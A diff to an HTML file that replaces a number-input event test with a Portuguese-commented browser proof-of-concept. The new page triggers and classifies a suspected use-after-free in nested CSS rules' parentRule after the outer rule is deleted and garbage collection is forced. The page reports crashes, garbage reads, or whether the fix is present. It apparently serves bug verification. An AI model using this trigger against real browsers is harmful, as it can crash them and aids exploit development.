@@ -1,43 +1,223 @@
-
 <!DOCTYPE html>
 <html>
 <head>
 <meta charset="utf-8">
-<title>Number Input Reentrancy</title>
+<title>PoC 34f6384 v5 — ordem do teste oficial</title>
 </head>
 <body>
-<input id="target" type="number" value="50">
 <pre id="log"></pre>
-
 <script>
-const input = document.getElementById("target");
-const log = document.getElementById("log");
-let changed = false;
+(function () {
+'use strict';
 
-function report(message) {
-    log.textContent += message + "\n";
+/* ════════════════ CONFIG ════════════════ */
+var CFG = {
+    runsPerExp: 3,     /* repeticoes por experimento */
+    maxGcCalls: 30,   /* limite de gc() por fase */
+    postGcCalls: 3     /* gc() extras com nested vivo apos a regra externa morrer */
+};
+
+/* ════════════════ SAIDA ════════════════ */
+var L = document.getElementById('log');
+function w(s)   { L.textContent += s + '\n'; }
+function sec(t) { w('\n=== ' + t + ' ==='); }
+
+/* ════════════════ gc() — funcao original do usuario ════════════════ */
+function gc() {
+    function gcRec(n) {
+        if (n < 1)
+            return {};
+        var temp = { i: "ab" + i + (i / 100000) };
+        temp += "foo";
+        gcRec(n - 1);
+    }
+    for (var i = 0; i < 10000; i++)
+        gcRec(10);
 }
 
-report("Initial type: " + input.type);
-report("Initial value: " + input.value);
+/* Cede o event loop: WeakRef mantem o alvo vivo ate o fim do job. */
+function tick() {
+    return new Promise(function (resolve) { setTimeout(resolve, 0); });
+}
 
-input.addEventListener("input", function(event) {
-    report("INPUT trusted=" + event.isTrusted);
-    report("Value: " + input.value);
-
-    if (!changed) {
-        changed = true;
-        report("Changing type...");
-        input.type = "text";
-        report("New type: " + input.type);
+/* Roda gc() ate o WeakRef ficar vazio ou estourar o limite. */
+async function gcUntilDead(wr, limit) {
+    var calls = 0;
+    while (calls < limit && wr.deref() !== undefined) {
+        gc(); calls++;
+        await tick();
     }
+    return { dead: wr.deref() === undefined, calls: calls };
+}
+
+/* ════════════════ EXPERIMENTOS ════════════════
+   E0  controle: regra sem nesting, wrapper deve morrer.
+   E2  retencao: nested criado ANTES do deleteRule, com o wrapper
+       externo ainda vivo. Hipotese: o wrapper externo nao morre
+       enquanto o nested existir.
+   E1  upstream: lista = sheet.cssRules[0].cssRules, deleteRule,
+       nested = lista[0], solta lista, gc() ate a lista morrer,
+       e so depois gc() extras com nested ainda vivo.
+       ATENCAO: E1 e a fase de risco (pode crashar o navegador).
+       Roda por ultimo de proposito.
+*/
+var EXPERIMENTS = [
+    { id: 'E0', name: 'CONTROLE: regra sem nesting',                        mode: 'plain'    },
+    { id: 'E2', name: 'RETENCAO: nested criado antes do deleteRule',        mode: 'retain'   },
+    { id: 'E1', name: 'UPSTREAM: lista -> delete -> nested -> solta lista', mode: 'upstream' }
+];
+
+/* ════════════════ SETUP ════════════════ */
+function newSheet() {
+    var el = document.createElement('style');
+    document.head.appendChild(el);
+    return { el: el, sheet: el.sheet };
+}
+
+/* ════════════════ CLASSIFICACAO ════════════════ */
+function classify(nested) {
+    var p;
+    try { p = nested.parentRule; }
+    catch (e) { return { cls: 'CRASH-1', detail: String(e) }; }
+
+    if (p === null)      return { cls: 'null', detail: 'back-pointer limpo (fix presente)' };
+    if (p === undefined) return { cls: 'undefined', detail: '' };
+
+    var ct;
+    try { ct = p.cssText; }
+    catch (e2) { return { cls: 'CRASH-2', detail: String(e2) }; }
+
+    if (typeof ct === 'string' && ct.indexOf('.outer') !== -1)
+        return { cls: 'alive', detail: 'externa C++ ainda viva' };
+
+    return { cls: 'GARBAGE', detail: JSON.stringify(String(ct).slice(0, 60)) };
+}
+
+/* ════════════════ RUN ════════════════ */
+async function runOne(exp) {
+    var s = newSheet();
+    var out = { collected: false, cls: '', detail: '', calls: 0 };
+
+    try {
+        if (exp.mode === 'plain') {
+            s.sheet.insertRule('.plain { color: red; }', 0);
+            var wrP = new WeakRef(s.sheet.cssRules[0]);
+            s.sheet.deleteRule(0);
+            var rP = await gcUntilDead(wrP, CFG.maxGcCalls);
+            out.collected = rP.dead; out.calls = rP.calls;
+            out.cls = rP.dead ? 'CONTROL-coletado' : 'CONTROL-NAO-coletado';
+        }
+
+        else if (exp.mode === 'retain') {
+            s.sheet.insertRule('.outer { color: red; & .nested { color: blue; } }', 0);
+            var outer = s.sheet.cssRules[0];
+            var wrO = new WeakRef(outer);
+            var nestedR = outer.cssRules[0];
+            outer = null;
+            s.sheet.deleteRule(0);
+            var rR = await gcUntilDead(wrO, CFG.maxGcCalls);
+            out.collected = rR.dead; out.calls = rR.calls;
+            out.cls = rR.dead ? 'OUTER-morreu' : 'OUTER-retido-pelo-nested';
+            nestedR = null;
+        }
+
+        else if (exp.mode === 'upstream') {
+            s.sheet.insertRule('.outer { color: red; & .nested { color: blue; } }', 0);
+            var list = s.sheet.cssRules[0].cssRules;
+            var wrL = new WeakRef(list);
+            s.sheet.deleteRule(0);
+
+            /* 1 gc() com a lista viva: como no teste oficial */
+            gc(); await tick();
+
+            var nested = list[0];
+            list = null;
+
+            w('   [RISCO] gc() com nested vivo: lista deve morrer e liberar a externa');
+            var rU = await gcUntilDead(wrL, CFG.maxGcCalls);
+            out.calls = rU.calls;
+            out.collected = rU.dead;
+
+            /* gc() extras com nested vivo: cada um visita nested, que
+               chama root(nested) e percorre m_parentRule */
+            w('   [RISCO] ' + CFG.postGcCalls + ' gc() extras com nested vivo');
+            for (var k = 0; k < CFG.postGcCalls; k++) { gc(); await tick(); }
+
+            var c = classify(nested);
+            out.cls = c.cls; out.detail = c.detail;
+            nested = null;
+        }
+    } catch (err) {
+        out.cls = 'EXCEPTION'; out.detail = String(err);
+    }
+
+    try { s.el.parentNode.removeChild(s.el); } catch (_) {}
+    return out;
+}
+
+/* ════════════════ MAIN ════════════════ */
+async function main() {
+    w('=== PoC 34f6384 v5 — ordem do teste oficial ===');
+    w('UA: ' + navigator.userAgent);
+    w('Config: runs=' + CFG.runsPerExp + ' maxGcCalls=' + CFG.maxGcCalls + ' postGcCalls=' + CFG.postGcCalls);
+
+    sec('PRE-FLIGHT: canario WeakRef com gc()');
+    var canary = { c: 1 };
+    var wrC = new WeakRef(canary);
+    canary = null;
+    await tick();
+    var rc = await gcUntilDead(wrC, CFG.maxGcCalls);
+    rc.dead ? w('[OK]   canario coletado apos ' + rc.calls + ' gc()')
+            : w('[FAIL] canario NAO coletado apos ' + rc.calls + ' gc()');
+
+    var summary = [];
+
+    for (var e = 0; e < EXPERIMENTS.length; e++) {
+        var exp = EXPERIMENTS[e];
+        sec(exp.id + ': ' + exp.name);
+
+        var counts = {}, okN = 0;
+        for (var r = 0; r < CFG.runsPerExp; r++) {
+            var res = await runOne(exp);
+            w('[' + exp.id + '#' + r + '] coletado=' + res.collected + ' (gc=' + res.calls + ') -> ' +
+              res.cls + (res.detail ? '  |  ' + res.detail : ''));
+            counts[res.cls] = (counts[res.cls] || 0) + 1;
+            if (res.collected) okN++;
+            await new Promise(function (ok) { setTimeout(ok, 300); });
+        }
+        summary.push({ id: exp.id, collected: okN, counts: counts });
+    }
+
+    sec('RESUMO');
+    summary.forEach(function (s) {
+        w(s.id + '  coletados=' + s.collected + '/' + CFG.runsPerExp + '  ' + JSON.stringify(s.counts));
+    });
+
+    sec('VEREDITO');
+    var E0 = summary[0], E2 = summary[1], E1 = summary[2];
+
+    if (E0.collected === 0)
+        w('>>> CONTROLE nao coletou: gc() nao mata wrapper de regra. Problema de GC.');
+    if (E2.collected > 0)
+        w('>>> E2: externa morreu com nested vivo. Hipotese de retencao NAO confirmada.');
+    else
+        w('>>> E2: externa retida enquanto o nested existe (retencao confirmada).');
+
+    var crash = (E1.counts['CRASH-1'] || 0) + (E1.counts['CRASH-2'] || 0);
+    if (crash)                          w('>>> E1: CRASH. Evidencia forte de UAF em m_parentRule.');
+    else if (E1.counts['GARBAGE'])      w('>>> E1: GARBAGE. Possivel UAF silencioso.');
+    else if (E1.counts['null'])         w('>>> E1: null. Fix 34f6384 presente.');
+    else if (E1.counts['alive'])        w('>>> E1: externa viva apos a lista morrer. Investigar.');
+
+    sec('FIM');
+    w('Data: ' + new Date().toISOString());
+}
+
+main().catch(function (e) {
+    w('[ERRO FATAL] ' + e + (e.stack ? '\n' + e.stack : ''));
 });
 
-input.addEventListener("change", function(event) {
-    report("CHANGE trusted=" + event.isTrusted);
-});
-
-input.focus();
+}());
 </script>
 </body>
 </html>
